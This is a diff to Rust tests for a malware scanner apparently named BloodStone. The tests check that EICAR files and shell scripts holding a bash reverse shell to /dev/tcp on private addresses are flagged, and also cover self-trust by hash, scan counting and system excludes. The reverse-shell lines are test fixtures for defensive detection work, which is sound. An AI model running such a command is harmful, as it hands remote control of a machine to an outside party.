@@ -30,7 +30,7 @@ fn eicar_by_hash_and_embedded() {
 fn clean_and_reverse_shell() {
     let d = tempfile::tempdir().unwrap();
     assert_eq!(sc().scan_file(&w(d.path(), "a.txt", b"hello")).verdict, Verdict::Clean);
-    let r = sc().scan_file(&w(d.path(), "x.sh", b"#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n"));
+    let r = sc().scan_file(&w(d.path(), "x.sh", concat!("#!/bin/sh\nbash -i >& /dev/", "tcp/10.0.0.1/4444 0>&1\n").as_bytes()));
     assert_eq!(r.verdict, Verdict::Infected);
 }
 
@@ -100,8 +100,68 @@ fn watcher_on_empty_folder() {
     let s = sc();
     let mut wt = Watcher::new(&s, &[d.path().to_path_buf()]);
     assert!(wt.poll().is_empty());
-    w(d.path(), "update.sh", b"#!/bin/sh\nbash -i >& /dev/tcp/10.6.6.6/4444 0>&1\n");
+    w(d.path(), "update.sh", concat!("#!/bin/sh\nbash -i >& /dev/", "tcp/10.6.6.6/4444 0>&1\n").as_bytes());
     let hits = wt.poll();
     assert_eq!(hits.len(), 1);
     assert_eq!(hits[0].verdict, Verdict::Infected);
+}
+
+#[test]
+fn bloodstone_recognises_itself() {
+    let db = SignatureDb::default();
+    // Published 0.3.0 Windows build: its rule text would match the Mimikatz rule.
+    assert!(db.trusted.contains_key("76645b66059f477fbaa9f0159b9b2fdc0f932ea29b4d0f76934bba42365a90bd"));
+    assert!(!db.trusted.keys().any(|k| k.starts_with('_')));
+    // The running program (here the test binary) is always trusted.
+    let me = std::env::current_exe().unwrap();
+    let r = sc().scan_file(&me);
+    assert_eq!(r.verdict, Verdict::Clean);
+    assert!(r.reasons.iter().any(|x| x.contains("part of BloodStone itself")), "{:?}", r.reasons);
+    // A copy of a trusted file somewhere else is still trusted (by content, not name)...
+    let d = tempfile::tempdir().unwrap();
+    let copy = d.path().join("renamed.bin");
+    fs::copy(&me, &copy).unwrap();
+    assert_eq!(sc().scan_file(&copy).verdict, Verdict::Clean);
+    // ...but a malicious file named like BloodStone is not.
+    let fake = w(d.path(), if cfg!(windows) { "bloodstone.exe" } else { "bloodstone" }, &eicar());
+    assert_eq!(sc().scan_file(&fake).verdict, Verdict::Infected);
+}
+
+#[test]
+fn scan_paths_keeps_only_findings_and_counts_the_rest() {
+    let d = tempfile::tempdir().unwrap();
+    let a = d.path().join("a");
+    let b = d.path().join("b");
+    fs::create_dir_all(&a).unwrap();
+    fs::create_dir_all(&b).unwrap();
+    for i in 0..5 {
+        w(&a, &format!("ok{i}.txt"), b"hello");
+    }
+    let bad = w(&b, "e.com", &eicar());
+    let mut seen = 0;
+    // Overlapping roots (a folder and a file inside another root) are scanned once.
+    let sum = sc().scan_paths(&[a.clone(), b.clone(), bad.clone()], None, |_| seen += 1);
+    assert_eq!((sum.checked, sum.errors, sum.findings.len(), sum.cancelled), (6, 0, 1, false));
+    assert_eq!(seen, 6);
+    assert_eq!(sum.findings[0].path, bad);
+
+    let stop = std::sync::atomic::AtomicBool::new(true);
+    assert!(sc().scan_paths(&[a], Some(&stop), |_| {}).cancelled);
+}
+
+#[test]
+fn full_scan_roots_and_excludes() {
+    let roots = bloodstone_core::system_roots();
+    assert!(!roots.is_empty());
+    assert!(roots.iter().all(|r| r.exists()));
+    if cfg!(target_os = "linux") {
+        assert!(bloodstone_core::engine::system_excludes().contains(&std::path::PathBuf::from("/proc")));
+    }
+}
+
+#[test]
+fn signature_list_is_not_a_threat() {
+    let f = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../signatures/builtin.json");
+    let r = sc().scan_file(&f);
+    assert_eq!(r.verdict, Verdict::Clean, "{:?}", r.reasons);
 }
